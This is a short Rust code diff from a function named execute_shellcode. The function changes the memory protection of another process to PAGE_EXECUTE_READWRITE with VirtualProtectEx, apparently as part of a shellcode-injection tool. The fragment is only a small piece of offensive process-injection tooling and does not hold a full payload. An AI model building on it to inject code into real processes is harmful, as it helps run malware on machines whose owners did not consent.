@@ -91,7 +91,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
             process_handle,
             address,
             shellcode_size,
-            PAGE_EXECUTE_READ,
+            PAGE_EXECUTE_READWRITE,
             &mut old_protection,
         )
     }
@@ -106,7 +106,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
 
     println!(
         "[+] VirtualProtectEx OK: 0x{:x} size={}  old=0x{:x} new=0x{:x}\n",
-        result, shellcode_size, old_protection.0, PAGE_EXECUTE_READ.0
+        result, shellcode_size, old_protection.0, PAGE_EXECUTE_READWRITE.0
     );
 
     let Some(main_thread) = get_main_thread_id(process_id) else {
